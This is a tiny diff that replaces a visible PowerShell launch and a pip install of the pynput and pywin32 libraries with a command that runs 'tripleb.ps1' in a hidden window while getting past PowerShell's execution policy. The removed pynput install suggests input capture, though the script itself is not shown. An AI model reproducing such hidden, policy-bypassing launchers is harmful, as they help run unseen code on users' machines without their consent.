@@ -1,4 +1,1 @@
-powershell -ExecutionPolicy Bypass -File "FILEPATHTHATYOUCOPIED"
-
-
-py -m pip install pynput pywin32
+start "" powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -File "tripleb.ps1"
